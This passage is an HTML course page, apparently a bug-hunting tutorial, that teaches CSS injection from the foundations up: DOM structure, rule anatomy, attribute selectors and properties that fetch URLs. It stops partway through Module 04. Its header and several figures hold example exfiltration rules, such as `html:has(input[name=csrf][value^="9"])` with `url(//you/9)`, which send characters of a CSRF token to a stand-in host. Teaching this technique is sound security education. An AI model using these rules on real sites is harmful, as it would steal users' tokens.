@@ -1,0 +1,1616 @@
+<title>CSS Injection Field Manual</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Bricolage+Grotesque:opsz,wght@12..96,500;12..96,700&family=IBM+Plex+Sans:ital,wght@0,400;0,500;0,600;1,400&family=JetBrains+Mono:wght@400;600&display=swap">
+<style>
+:root{
+  color-scheme: light;
+  --page:#E7E9EC; --paper:#FFFFFF; --soft:#F6F7F8; --code:#F0F1F3;
+  --ink:#1D2126; --ink2:#3F454D; --muted:#6A717B; --line:#D6DADF; --line2:#B9BEC5; --dark:#2D3239;
+  --red:#B03A2E; --red-soft:#FBEAE7;
+  --ok:#2F6B40; --ok-soft:#E3EEE6; --bad:#8F2C24; --bad-soft:#F5E3E0;
+  --warn:#76580F; --warn-soft:#F3ECD9; --info:#3D4A72; --info-soft:#E5E8F0;
+  --display:"Bricolage Grotesque","Segoe UI",system-ui,sans-serif;
+  --body:"IBM Plex Sans","Segoe UI",system-ui,-apple-system,sans-serif;
+  --mono:"JetBrains Mono",ui-monospace,"SFMono-Regular",Menlo,Consolas,monospace;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{background:var(--page);color:var(--ink);font-family:var(--body);font-size:16px;line-height:1.62;margin:0}
+a{color:var(--ink);text-decoration-color:var(--line2);text-underline-offset:3px}
+a:hover{text-decoration-color:var(--ink)}
+a:focus-visible,button:focus-visible,summary:focus-visible,input:focus-visible{outline:2px solid var(--dark);outline-offset:2px;border-radius:3px}
+code,pre,kbd{font-family:var(--mono);font-size:.86em}
+:not(pre)>code{background:var(--code);color:var(--ink);padding:.08em .36em;border-radius:4px;border:1px solid var(--line);overflow-wrap:anywhere}
+.wrap{display:grid;grid-template-columns:250px minmax(0,1fr);gap:32px;max-width:1220px;margin:0 auto;padding-inline:24px;padding-block:24px 96px}
+
+/* nav */
+nav.toc{position:sticky;top:calc(env(safe-area-inset-top,0px) + 20px);align-self:start;max-height:calc(100vh - 40px);overflow:auto;font-size:14px;padding-right:4px}
+nav.toc summary{font-family:var(--display);font-weight:700;font-size:15px;cursor:pointer;list-style:none;padding:6px 8px;color:var(--ink)}
+nav.toc summary::-webkit-details-marker{display:none}
+nav.toc .part{font:600 11px var(--body);letter-spacing:.08em;text-transform:uppercase;color:var(--muted);margin:16px 8px 4px}
+nav.toc ol{list-style:none;margin:0;padding:0;display:grid;gap:1px}
+nav.toc a{display:grid;grid-template-columns:28px 1fr;gap:6px;text-decoration:none;color:var(--ink2);padding:5px 8px;border-radius:6px;line-height:1.35}
+nav.toc a .n{font-family:var(--mono);font-size:12px;color:var(--muted);padding-top:1px}
+nav.toc a:hover{background:var(--paper);color:var(--ink)}
+nav.toc a.active{background:var(--dark);color:#fff}
+nav.toc a.active .n{color:#C9CDD3}
+.toc-meta{margin:18px 8px 0;padding-top:14px;border-top:1px solid var(--line2);color:var(--muted);font-size:12.5px;line-height:1.7}
+
+/* paper */
+main{background:var(--paper);border:1px solid var(--line);border-radius:14px;padding:12px 52px 56px;min-width:0}
+header.hero{padding-block:30px 26px;border-bottom:1px solid var(--line)}
+.kicker{font-family:var(--mono);font-size:12.5px;color:var(--muted);overflow-wrap:anywhere}
+h1{font-family:var(--display);font-weight:700;font-size:clamp(34px,5vw,50px);line-height:1.04;letter-spacing:-.02em;margin:10px 0 14px;text-wrap:balance}
+.lede{font-size:18px;color:var(--ink2);max-width:64ch;margin:0}
+.stats{display:flex;flex-wrap:wrap;gap:10px 30px;margin-top:22px;font-size:14px;color:var(--muted)}
+.stats b{font-family:var(--display);font-size:22px;color:var(--ink);display:block;line-height:1.1;font-variant-numeric:tabular-nums}
+.howto{margin-top:22px;display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:12px}
+.howto div{background:var(--soft);border:1px solid var(--line);border-radius:10px;padding:12px 14px;font-size:14px;color:var(--ink2)}
+.howto b{display:block;color:var(--ink);font-size:14.5px;margin-bottom:2px}
+.partband{margin:56px 0 0;padding:14px 18px;background:var(--dark);color:#fff;border-radius:10px;display:flex;flex-wrap:wrap;align-items:baseline;gap:4px 14px}
+.partband b{font-family:var(--display);font-size:20px;font-weight:700}
+.partband span{color:#C9CDD3;font-size:14px}
+section.mod{padding-top:44px;scroll-margin-top:16px}
+.eyebrow{font-family:var(--mono);font-size:12.5px;color:var(--muted);display:block;margin-bottom:6px;overflow-wrap:anywhere}
+h2{font-family:var(--display);font-weight:700;font-size:clamp(25px,3.2vw,32px);line-height:1.12;letter-spacing:-.015em;margin:0 0 10px;text-wrap:balance}
+h2 .num{color:var(--line2);margin-right:.32em;font-variant-numeric:tabular-nums}
+h3{font-family:var(--display);font-weight:700;font-size:20px;line-height:1.25;margin:32px 0 8px;text-wrap:balance}
+h4{font-size:15px;font-weight:600;margin:20px 0 6px}
+p{margin:0 0 14px}
+ul,ol{padding-left:22px;margin:0 0 14px}
+li{margin:4px 0}
+.goal{font-size:17px;color:var(--ink2);margin-bottom:20px;max-width:66ch}
+pre{background:var(--code);color:var(--ink);padding:14px 16px;border-radius:8px;border:1px solid var(--line);overflow-x:auto;line-height:1.5;margin:0;font-size:13.5px;tab-size:2}
+.code{position:relative;margin:12px 0 18px}
+.code .cap{font-family:var(--mono);font-size:11.5px;color:var(--muted);margin-bottom:4px;display:block}
+.copy{position:absolute;top:26px;right:8px;font:600 11px var(--body);letter-spacing:.04em;text-transform:uppercase;background:var(--paper);color:var(--muted);border:1px solid var(--line);border-radius:5px;padding:3px 8px;cursor:pointer}
+.copy:hover{color:var(--ink)}
+.c{color:var(--muted)}
+.r{color:var(--red)}
+.tbl{overflow-x:auto;margin:12px 0 20px;border:1px solid var(--line);border-radius:8px}
+table{border-collapse:collapse;width:100%;font-size:14px;line-height:1.45}
+th,td{text-align:left;vertical-align:top;padding:9px 12px;border-bottom:1px solid var(--line)}
+tr:last-child td{border-bottom:none}
+th{font-weight:600;font-size:12px;letter-spacing:.05em;text-transform:uppercase;color:var(--muted);background:var(--soft)}
+td code{font-size:.82em}
+.num-col{font-variant-numeric:tabular-nums;white-space:nowrap}
+.chip{display:inline-block;font:600 11px/1.6 var(--body);letter-spacing:.05em;text-transform:uppercase;padding:0 7px;border-radius:999px;white-space:nowrap;vertical-align:1px}
+.works{background:var(--ok-soft);color:var(--ok)}
+.dead{background:var(--bad-soft);color:var(--bad)}
+.unv{background:var(--warn-soft);color:var(--warn)}
+.labobs{background:var(--info-soft);color:var(--info)}
+.pay{background:var(--code);color:var(--ink);border:1px solid var(--line)}
+.case{border:1px solid var(--line);background:var(--soft);border-radius:10px;padding:14px 16px;margin:16px 0}
+.case .hd{display:flex;flex-wrap:wrap;align-items:baseline;gap:6px 10px;margin-bottom:6px}
+.case .hd b{font-family:var(--display);font-size:16px}
+.case .hd .src{font-family:var(--mono);font-size:12px;color:var(--muted)}
+.case p:last-child{margin-bottom:0}
+.lab{border:1.5px dashed var(--line2);border-radius:10px;padding:14px 18px;margin:22px 0}
+.lab .hd{font-family:var(--display);font-weight:700;font-size:16px;margin-bottom:6px}
+.lab .hd span{font-family:var(--body);font-weight:500;font-size:13px;color:var(--muted);margin-left:6px}
+.lab ol{margin-bottom:0}
+.rule{border-left:3px solid var(--dark);padding:4px 0 4px 14px;margin:18px 0;font-size:16.5px}
+.rule p:last-child{margin-bottom:0}
+.words{display:grid;grid-template-columns:max-content 1fr;gap:6px 16px;margin:12px 0 18px;font-size:15px}
+.words dt{font-family:var(--mono);font-size:13.5px;background:var(--code);border:1px solid var(--line);border-radius:4px;padding:1px 7px;align-self:start}
+.words dd{margin:0;color:var(--ink2)}
+.qa{margin:14px 0 6px}
+.qa details{border-bottom:1px solid var(--line);padding:8px 0}
+.qa summary{cursor:pointer;font-weight:500}
+.qa details p{margin:8px 0 2px;color:var(--ink2)}
+
+/* figures */
+figure.fig{margin:22px 0 24px;padding:16px 16px 12px;border:1px solid var(--line);border-radius:10px;background:var(--soft)}
+.fig .sv{overflow-x:auto}
+.fig svg{display:block;width:100%;min-width:620px;height:auto;font-family:var(--mono);font-size:12px}
+.fig figcaption{font-size:13.5px;color:var(--ink2);margin-top:10px;line-height:1.5}
+.fig figcaption b{color:var(--ink)}
+svg .bx{fill:#FFFFFF;stroke:#3A3F47;stroke-width:1.25}
+svg .bg{fill:#EEF0F2;stroke:#B9BEC5;stroke-width:1}
+svg .gr{fill:#E2E5E9;stroke:#9AA0A8;stroke-width:1}
+svg .atk{fill:#FBEAE7;stroke:#B03A2E;stroke-width:1.5}
+svg .atkline{fill:none;stroke:#B03A2E;stroke-width:1.5}
+svg .ln{fill:none;stroke:#3A3F47;stroke-width:1.25}
+svg .lnl{fill:none;stroke:#9AA0A8;stroke-width:1.25}
+svg .dash{stroke-dasharray:5 4}
+svg .t{fill:#1D2126}
+svg .m{fill:#6A717B}
+svg .rt{fill:#B03A2E}
+svg .b{font-weight:600}
+svg .sans{font-family:"IBM Plex Sans","Segoe UI",system-ui,sans-serif}
+svg .s11{font-size:11px}
+svg .s13{font-size:13px}
+svg .s15{font-size:15px}
+pre.mermaid{background:var(--paper);border:1px solid var(--line);min-width:0}
+
+/* checklist */
+.check{margin:18px 0}
+.check label{display:grid;grid-template-columns:22px 1fr;gap:8px;padding:7px 0;border-bottom:1px solid var(--line);cursor:pointer}
+.check input{margin-top:5px;accent-color:var(--dark);width:16px;height:16px}
+.check label:has(input:checked) span{color:var(--muted);text-decoration:line-through;text-decoration-color:var(--line2)}
+.progress{display:flex;align-items:center;gap:12px;font-size:14px;color:var(--muted);margin:10px 0}
+.bar{flex:1;height:6px;background:var(--line);border-radius:3px;overflow:hidden;max-width:260px}
+.bar i{display:block;height:100%;width:0;background:var(--dark);transition:width .25s}
+.btn{font:600 13px var(--body);background:var(--paper);color:var(--ink);border:1px solid var(--line2);border-radius:6px;padding:5px 10px;cursor:pointer}
+.src-list{font-size:14px}
+.src-list li{margin:3px 0}
+footer{margin-top:56px;padding-top:18px;border-top:1px solid var(--line);font-size:13px;color:var(--muted)}
+
+@media (max-width:960px){
+  .wrap{grid-template-columns:1fr;gap:12px;padding-inline:12px;padding-block:12px 80px}
+  nav.toc{position:static;max-height:none;border:1px solid var(--line);border-radius:10px;padding:4px 8px;background:var(--paper)}
+  nav.toc summary::after{content:" ▾";color:var(--muted)}
+  main{padding:4px 18px 40px}
+  .howto{grid-template-columns:1fr}
+  .words{grid-template-columns:1fr}
+}
+@media (prefers-reduced-motion: reduce){*{transition:none!important}html{scroll-behavior:auto}}
+</style>
+
+<div class="wrap">
+<nav class="toc" aria-label="Course map">
+  <details id="tocd" open>
+    <summary>Course map</summary>
+    <div class="part">Part I · Foundations</div>
+    <ol>
+      <li><a href="#f1"><span class="n">01</span><span>How a page is built</span></a></li>
+      <li><a href="#f2"><span class="n">02</span><span>Anatomy of a CSS rule</span></a></li>
+      <li><a href="#f3"><span class="n">03</span><span>Selectors</span></a></li>
+      <li><a href="#f4"><span class="n">04</span><span>Properties that matter</span></a></li>
+      <li><a href="#f5"><span class="n">05</span><span>Who wins: the cascade</span></a></li>
+      <li><a href="#f6"><span class="n">06</span><span>Where CSS lives</span></a></li>
+      <li><a href="#f7"><span class="n">07</span><span>Your toolkit &amp; playground</span></a></li>
+    </ol>
+    <div class="part">Part II · The attack</div>
+    <ol>
+      <li><a href="#a1"><span class="n">08</span><span>What it pays, and why</span></a></li>
+      <li><a href="#a2"><span class="n">09</span><span>Grammar for attackers</span></a></li>
+      <li><a href="#a3"><span class="n">10</span><span>Finding injection points</span></a></li>
+      <li><a href="#a4"><span class="n">11</span><span>Breaking out &amp; bypass</span></a></li>
+      <li><a href="#a5"><span class="n">12</span><span>Exfil I: attributes</span></a></li>
+      <li><a href="#a6"><span class="n">13</span><span>Exfil II: whole tokens</span></a></li>
+      <li><a href="#a7"><span class="n">14</span><span>Exfil III: text nodes</span></a></li>
+      <li><a href="#a8"><span class="n">15</span><span>Style-attribute-only</span></a></li>
+      <li><a href="#a9"><span class="n">16</span><span>UI impact that pays</span></a></li>
+      <li><a href="#a10"><span class="n">17</span><span>CSP: what blocks what</span></a></li>
+      <li><a href="#a11"><span class="n">18</span><span>Escalating to script</span></a></li>
+      <li><a href="#a12"><span class="n">19</span><span>Where the bugs live</span></a></li>
+      <li><a href="#a13"><span class="n">20</span><span>Proof &amp; report</span></a></li>
+    </ol>
+    <div class="part">Part III · Practice</div>
+    <ol>
+      <li><a href="#p1"><span class="n">21</span><span>Never-miss checklist</span></a></li>
+      <li><a href="#p2"><span class="n">22</span><span>Practice path</span></a></li>
+      <li><a href="#src"><span class="n">§</span><span>Sources</span></a></li>
+    </ol>
+  </details>
+  <div class="toc-meta">Research cut-off 2026-11-08.<br><span class="chip works">works</span> <span class="chip dead">dead</span> <span class="chip unv">unverified</span> <span class="chip labobs">lab-observed</span><br>In every drawing, <b style="color:var(--red)">red</b> = what the attacker controls.</div>
+</nav>
+
+<main>
+<header class="hero">
+  <span class="kicker">html:has(input[name=csrf][value^="9"]) { background: url(//you/9) }</span>
+  <h1>CSS Injection Field Manual</h1>
+  <p class="lede">From "I don't know CSS" to the bug most hunters walk past. Part I teaches the CSS you need from zero. Part II is the attack, with every technique tied to a disclosed report, a CVE or primary research, and tagged with its 2026 status. Part III is a checklist and a practice path you run yourself.</p>
+  <div class="stats">
+    <span><b>29</b>disclosed reports &amp; write-ups</span>
+    <span><b>65</b>CVE / advisory rows</span>
+    <span><b>40+</b>primary research sources</span>
+    <span><b>21</b>drawings</span>
+  </div>
+  <div class="howto">
+    <div><b>Read in order</b>Part I builds every word Part II uses. If a term in Part II is unfamiliar, it's defined in Part I.</div>
+    <div><b>Do the labs</b>Each module ends with steps you type yourself. Bring the result back and we go through it.</div>
+    <div><b>Red = attacker</b>In every drawing, red marks the part the attacker controls. Grey is the site and the browser.</div>
+  </div>
+</header>
+
+<div class="partband" id="part1"><b>Part I · Foundations</b><span>The CSS you need, from zero. About 2 hours with the labs.</span></div>
+
+<!-- ============================================================ F1 -->
+<section class="mod" id="f1">
+  <span class="eyebrow">document → elements → attributes + text</span>
+  <h2><span class="num">01</span>How a page is built</h2>
+  <p class="goal">Before CSS, you need the thing CSS styles: the page's tree of elements. Everything an attacker can steal with CSS lives in this tree.</p>
+
+  <p>A web page arrives as <b>HTML</b>: text with tags like <code>&lt;form&gt;</code> and <code>&lt;input&gt;</code>. The browser reads that text and builds a <b>tree</b> in memory called the <b>DOM</b>. Every tag becomes an <b>element</b> (a node in the tree), and elements sit inside other elements as parents and children.</p>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 780 284" role="img" aria-label="HTML source is parsed into a tree of elements; attributes hang on elements, text is a separate node">
+    <defs><marker id="m1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#3A3F47"/></marker></defs>
+    <rect class="bg" x="8" y="20" width="330" height="200" rx="6"/>
+    <text class="t" x="22" y="50">&lt;form action="/save"&gt;</text>
+    <text class="t" x="38" y="76">&lt;input type="hidden"</text>
+    <text class="t" x="62" y="98">name="csrf" value="9f3a1c"&gt;</text>
+    <text class="t" x="38" y="124">&lt;input name="email"</text>
+    <text class="t" x="62" y="146">value="me@mail.com"&gt;</text>
+    <text class="t" x="38" y="172">&lt;button&gt;Save&lt;/button&gt;</text>
+    <text class="t" x="22" y="198">&lt;/form&gt;</text>
+    <line class="ln" x1="346" y1="120" x2="394" y2="120" marker-end="url(#m1)"/>
+    <text class="m sans s11" x="370" y="108" text-anchor="middle">parses into</text>
+    <line class="ln" x1="585" y1="54" x2="466" y2="108"/>
+    <line class="ln" x1="585" y1="54" x2="585" y2="108"/>
+    <line class="ln" x1="585" y1="54" x2="697" y2="108"/>
+    <rect class="bx" x="530" y="24" width="110" height="30" rx="4"/>
+    <text class="t b" x="585" y="44" text-anchor="middle">form</text>
+    <rect class="bx dash" x="404" y="108" width="124" height="30" rx="4"/>
+    <text class="t" x="466" y="128" text-anchor="middle">input</text>
+    <rect class="bx" x="538" y="108" width="94" height="30" rx="4"/>
+    <text class="t" x="585" y="128" text-anchor="middle">input</text>
+    <rect class="bx" x="650" y="108" width="94" height="30" rx="4"/>
+    <text class="t" x="697" y="128" text-anchor="middle">button</text>
+    <text class="m s11" x="466" y="156" text-anchor="middle">name="csrf"</text>
+    <text class="m s11" x="466" y="172" text-anchor="middle">value="9f3a1c"</text>
+    <text class="m sans s11" x="466" y="190" text-anchor="middle">type=hidden: not drawn</text>
+    <text class="m s11" x="585" y="156" text-anchor="middle">name="email"</text>
+    <text class="m s11" x="585" y="172" text-anchor="middle">value="me@…"</text>
+    <line class="ln" x1="697" y1="138" x2="697" y2="196"/>
+    <rect class="bg dash" x="652" y="196" width="90" height="26" rx="4"/>
+    <text class="t" x="697" y="213" text-anchor="middle">"Save"</text>
+    <text class="m sans s11" x="697" y="238" text-anchor="middle">text node</text>
+    <text class="t sans s11" x="404" y="258">• attribute values (name, value): CSS selectors can test them</text>
+    <text class="t sans s11" x="404" y="276">• text like "Save": selectors cannot read it</text>
+  </svg></div>
+  <figcaption><b>The page as the browser sees it.</b> Attributes such as <code>name</code> and <code>value</code> hang on their element. The words between tags are a separate <em>text node</em>. A dashed box is an element that exists in the tree but is never drawn on screen.</figcaption></figure>
+
+  <dl class="words">
+    <dt>element</dt><dd>One tag in the tree: <code>&lt;input&gt;</code>, <code>&lt;div&gt;</code>, <code>&lt;button&gt;</code>.</dd>
+    <dt>attribute</dt><dd>A <code>name="value"</code> pair written inside the tag. <code>name="csrf"</code> and <code>value="9f3a1c"</code> are attributes.</dd>
+    <dt>text node</dt><dd>Plain words between tags, like <code>Save</code>.</dd>
+    <dt>parent / child</dt><dd>The <code>&lt;form&gt;</code> is the parent; the inputs inside it are its children.</dd>
+    <dt>sibling</dt><dd>Children of the same parent. The two inputs and the button are siblings.</dd>
+    <dt>ancestor</dt><dd>Any element above you in the tree: parent, grandparent, up to <code>&lt;html&gt;</code>.</dd>
+    <dt>rendered</dt><dd>Actually drawn on screen. <code>type="hidden"</code> inputs are in the tree but not rendered.</dd>
+  </dl>
+
+  <div class="rule"><p><b>Why this matters for attacks.</b> Secrets such as CSRF tokens usually sit in <b>attributes</b> (the hidden input's <code>value</code>). CSS can test attributes, which is the whole data-theft half of this course. CSS cannot read text nodes directly; that needs special font tricks (Module 14).</p></div>
+</section>
+
+<!-- ============================================================ F2 -->
+<section class="mod" id="f2">
+  <span class="eyebrow">selector { property: value; }</span>
+  <h2><span class="num">02</span>Anatomy of a CSS rule</h2>
+  <p class="goal">CSS is a list of rules. Each rule says "for <em>these</em> elements, set <em>these</em> properties". Learn the parts by name, because every breakout in Part II is about closing one part and opening another.</p>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 780 226" role="img" aria-label="A CSS rule: a selector, then braces containing declarations; each declaration is a property, a colon, a value, an optional !important flag, and a semicolon">
+    <path class="ln" d="M10,40 v-8 h694 v8"/>
+    <text class="m sans" x="357" y="22" text-anchor="middle">one rule</text>
+    <path class="ln" d="M228,62 v-8 h442 v8"/>
+    <text class="m sans" x="449" y="48" text-anchor="middle">one declaration</text>
+    <rect class="gr" x="10" y="70" width="176" height="36" rx="4"/><text class="t s13" x="98" y="93" text-anchor="middle">input[name="csrf"]</text>
+    <rect class="bx" x="194" y="70" width="26" height="36" rx="4"/><text class="t s13 b" x="207" y="93" text-anchor="middle">{</text>
+    <rect class="bx" x="228" y="70" width="150" height="36" rx="4"/><text class="t s13" x="303" y="93" text-anchor="middle">background-image</text>
+    <rect class="bx" x="386" y="70" width="22" height="36" rx="4"/><text class="t s13 b" x="397" y="93" text-anchor="middle">:</text>
+    <rect class="bx" x="416" y="70" width="112" height="36" rx="4"/><text class="t s13" x="472" y="93" text-anchor="middle">url(//c/x)</text>
+    <rect class="bx" x="536" y="70" width="104" height="36" rx="4"/><text class="t s13" x="588" y="93" text-anchor="middle">!important</text>
+    <rect class="bx" x="648" y="70" width="22" height="36" rx="4"/><text class="t s13 b" x="659" y="93" text-anchor="middle">;</text>
+    <rect class="bx" x="678" y="70" width="26" height="36" rx="4"/><text class="t s13 b" x="691" y="93" text-anchor="middle">}</text>
+    <line class="lnl" x1="98" y1="106" x2="98" y2="116"/><text class="m sans s11" x="98" y="128" text-anchor="middle">selector: which elements</text>
+    <line class="lnl" x1="303" y1="106" x2="303" y2="116"/><text class="m sans s11" x="303" y="128" text-anchor="middle">property</text>
+    <line class="lnl" x1="472" y1="106" x2="472" y2="116"/><text class="m sans s11" x="472" y="128" text-anchor="middle">value</text>
+    <line class="lnl" x1="659" y1="106" x2="659" y2="116"/><text class="m sans s11" x="659" y="128" text-anchor="middle">ends declaration</text>
+    <line class="lnl" x1="207" y1="106" x2="207" y2="134"/><text class="m sans s11" x="207" y="146" text-anchor="middle">opens block</text>
+    <line class="lnl" x1="588" y1="106" x2="588" y2="134"/><text class="m sans s11" x="588" y="146" text-anchor="middle">priority flag</text>
+    <line class="lnl" x1="691" y1="106" x2="691" y2="134"/><text class="m sans s11" x="691" y="146" text-anchor="middle">closes block</text>
+    <rect class="gr" x="10" y="176" width="118" height="34" rx="4"/><text class="t" x="69" y="198" text-anchor="middle">&lt;div style="</text>
+    <rect class="bx" x="136" y="176" width="214" height="34" rx="4"/><text class="t" x="243" y="198" text-anchor="middle">position:fixed; color:red</text>
+    <rect class="gr" x="358" y="176" width="38" height="34" rx="4"/><text class="t" x="377" y="198" text-anchor="middle">"&gt;</text>
+    <text class="t sans" x="410" y="190">inside style="…": declarations only</text>
+    <text class="m sans" x="410" y="208">no selector, no braces; applies to this one element</text>
+  </svg></div>
+  <figcaption><b>Top:</b> a full rule, as written in a stylesheet. <b>Bottom:</b> the same declarations written inside an element's <code>style</code> attribute. There is no selector there, because the target is the element the attribute sits on.</figcaption></figure>
+
+  <dl class="words">
+    <dt>selector</dt><dd>Picks the elements the rule applies to (Module 03).</dd>
+    <dt>{ }</dt><dd>Open and close the rule's block.</dd>
+    <dt>declaration</dt><dd><code>property: value</code>. One setting.</dd>
+    <dt>;</dt><dd>Ends a declaration. The next one starts after it.</dd>
+    <dt>!important</dt><dd>A flag after the value: "this declaration beats others". It does not change the value itself.</dd>
+    <dt>/* … */</dt><dd>A comment. The browser ignores it.</dd>
+    <dt>@rule</dt><dd>Special instructions starting with <code>@</code>: <code>@import</code> (load another stylesheet), <code>@font-face</code> (define a font), <code>@media</code> (only on some screens).</dd>
+  </dl>
+
+  <div class="qa">
+    <details><summary>Quiz: in <code>p { color: red; font-size: 20px }</code>, how many declarations are there, and what is the selector?</summary><p>Two declarations (<code>color: red</code> and <code>font-size: 20px</code>). The selector is <code>p</code>: every paragraph.</p></details>
+    <details><summary>Quiz: what does <code>!important</code> change in <code>position: fixed !important</code>?</summary><p>Only the priority. The value is still <code>fixed</code>. This is exactly the misunderstanding that the Roundcube sanitizer bug exploited (Module 11).</p></details>
+  </div>
+</section>
+
+<!-- ============================================================ F3 -->
+<section class="mod" id="f3">
+  <span class="eyebrow">form:has(input[name=csrf]) ~ *</span>
+  <h2><span class="num">03</span>Selectors: choosing elements</h2>
+  <p class="goal">The selector is how an attacker points at the secret. You need about fifteen of them.</p>
+
+  <div class="tbl"><table>
+    <thead><tr><th>Selector</th><th>Picks</th><th>Example</th></tr></thead>
+    <tbody>
+      <tr><td><code>p</code></td><td>every element with that tag</td><td><code>input</code> → all inputs</td></tr>
+      <tr><td><code>.name</code></td><td>elements with <code>class="name"</code></td><td><code>.btn</code></td></tr>
+      <tr><td><code>#name</code></td><td>the element with <code>id="name"</code></td><td><code>#login</code></td></tr>
+      <tr><td><code>*</code></td><td>every element</td><td><code>*{outline:1px solid red}</code></td></tr>
+      <tr><td><code>[attr]</code></td><td>has the attribute</td><td><code>[nonce]</code></td></tr>
+      <tr><td><code>[attr="v"]</code></td><td>attribute is exactly v</td><td><code>input[name="csrf"]</code></td></tr>
+      <tr><td><code>[attr^="v"]</code></td><td>attribute <b>starts with</b> v</td><td><code>[value^="9"]</code> ← the exfil workhorse</td></tr>
+      <tr><td><code>[attr$="v"]</code></td><td>attribute <b>ends with</b> v</td><td><code>[value$="c"]</code></td></tr>
+      <tr><td><code>[attr*="v"]</code></td><td>attribute <b>contains</b> v</td><td><code>[href*="token="]</code></td></tr>
+      <tr><td><code>[attr="v" i]</code></td><td>case-insensitive match</td><td><code>[value^="ab" i]</code></td></tr>
+      <tr><td><code>A B</code></td><td>B anywhere inside A</td><td><code>form input</code></td></tr>
+      <tr><td><code>A &gt; B</code></td><td>B directly inside A</td><td><code>form &gt; input</code></td></tr>
+      <tr><td><code>A + B</code></td><td>B immediately after A (same parent)</td><td><code>input + button</code></td></tr>
+      <tr><td><code>A ~ B</code></td><td>any B after A (same parent)</td><td><code>input[name=csrf] ~ *</code></td></tr>
+      <tr><td><code>A:has(B)</code></td><td>A <b>that contains</b> a B (looks downwards)</td><td><code>html:has(input[name=csrf])</code></td></tr>
+      <tr><td><code>:not(X)</code></td><td>elements that are not X</td><td><code>input:not([type=hidden])</code></td></tr>
+      <tr><td><code>:checked</code></td><td>ticked checkbox/radio, selected option</td><td><code>option:checked</code></td></tr>
+      <tr><td><code>::before</code> / <code>::after</code></td><td>a fake extra box drawn inside the element (needs <code>content</code>)</td><td><code>a::after{content:"!"}</code></td></tr>
+    </tbody>
+  </table></div>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 800 290" role="img" aria-label="Four selectors pointing at the same hidden input from different positions: the root via has, the form via has, the input itself, and a later sibling">
+    <defs><marker id="m3" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#B03A2E"/></marker></defs>
+    <line class="ln" x1="390" y1="46" x2="390" y2="76"/>
+    <line class="ln" x1="390" y1="106" x2="390" y2="136"/>
+    <line class="ln" x1="390" y1="166" x2="255" y2="216"/>
+    <line class="ln" x1="390" y1="166" x2="390" y2="216"/>
+    <line class="ln" x1="390" y1="166" x2="525" y2="216"/>
+    <rect class="bx" x="335" y="16" width="110" height="30" rx="4"/><text class="t b" x="390" y="36" text-anchor="middle">html</text>
+    <rect class="bx" x="335" y="76" width="110" height="30" rx="4"/><text class="t" x="390" y="96" text-anchor="middle">body</text>
+    <rect class="bx" x="335" y="136" width="110" height="30" rx="4"/><text class="t" x="390" y="156" text-anchor="middle">form</text>
+    <rect class="bx dash" x="195" y="216" width="120" height="30" rx="4"/><text class="t" x="255" y="236" text-anchor="middle">input (hidden)</text>
+    <rect class="bx" x="335" y="216" width="110" height="30" rx="4"/><text class="t" x="390" y="236" text-anchor="middle">input</text>
+    <rect class="bx" x="470" y="216" width="110" height="30" rx="4"/><text class="t" x="525" y="236" text-anchor="middle">button</text>
+    <text class="m s11" x="255" y="264" text-anchor="middle">name="csrf" value="9f3a1c"</text>
+    <text class="m sans s11" x="255" y="280" text-anchor="middle">not drawn: can't fire a request</text>
+    <text class="rt" x="12" y="36">html:has(input[name=csrf])</text>
+    <line class="atkline" x1="206" y1="31" x2="331" y2="31" marker-end="url(#m3)"/>
+    <text class="m sans s11" x="12" y="52">the root: always drawn</text>
+    <text class="rt" x="12" y="156">form:has(input[name=csrf])</text>
+    <line class="atkline" x1="206" y1="151" x2="331" y2="151" marker-end="url(#m3)"/>
+    <text class="m sans s11" x="12" y="172">an ancestor that contains it</text>
+    <text class="rt" x="12" y="236">input[name=csrf]</text>
+    <line class="atkline" x1="134" y1="231" x2="191" y2="231" marker-end="url(#m3)"/>
+    <text class="m sans s11" x="12" y="252">the input itself</text>
+    <text class="m sans s11" x="560" y="160">a later sibling</text>
+    <text class="rt" x="560" y="176">input[name=csrf] ~ button</text>
+    <line class="atkline" x1="600" y1="182" x2="548" y2="213" marker-end="url(#m3)"/>
+  </svg></div>
+  <figcaption><b>Four ways to point at one hidden secret.</b> The hidden input itself is never drawn, so it can't trigger a request (Module 04 explains why that matters). The attacker therefore styles something that <em>is</em> drawn, chosen by its relation to the secret: the root (<code>html:has(…)</code>), an ancestor (<code>form:has(…)</code>) or a later sibling (<code>~</code>).</figcaption></figure>
+
+  <div class="lab"><div class="hd">Your turn<span>15 min</span></div>
+    <ol>
+      <li>Open any page, press <kbd>F12</kbd> and go to the <b>Console</b> tab.</li>
+      <li>Type <code>document.querySelectorAll('input[type=hidden]')</code> and press Enter. That's the same selector language CSS uses, and it shows which elements match.</li>
+      <li>Try <code>document.querySelectorAll('html:has(input[type=hidden])')</code>: one result (the root) if the page has any hidden input.</li>
+      <li>Try <code>document.querySelectorAll('[name*=token i], [name*=csrf i]')</code>. You've just done your first "where are the secrets" inventory.</li>
+    </ol>
+  </div>
+</section>
+
+<!-- ============================================================ F4 -->
+<section class="mod" id="f4">
+  <span class="eyebrow">position: fixed; inset: 0; z-index: 2147483647</span>
+  <h2><span class="num">04</span>Properties that matter to attackers</h2>
+  <p class="goal">CSS has hundreds of properties. An attacker uses four families.</p>
+
+  <h3>Family 1: properties that make the browser download a URL</h3>
+  <p>These are the only way CSS can "send" anything. If a rule with one of these applies, the browser makes a request to the URL, and the URL can contain information.</p>
+  <div class="tbl"><table>
+    <thead><tr><th>Property</th><th>Example</th><th>Fires when</th></tr></thead>
+    <tbody>
+      <tr><td><code>background-image</code></td><td><code>background-image:url(//c/x)</code></td><td>the element is drawn</td></tr>
+      <tr><td><code>list-style-image</code>, <code>border-image</code>, <code>mask-image</code>, <code>cursor</code></td><td><code>cursor:url(//c/x),auto</code></td><td>the element is drawn (cursor needs no hover)</td></tr>
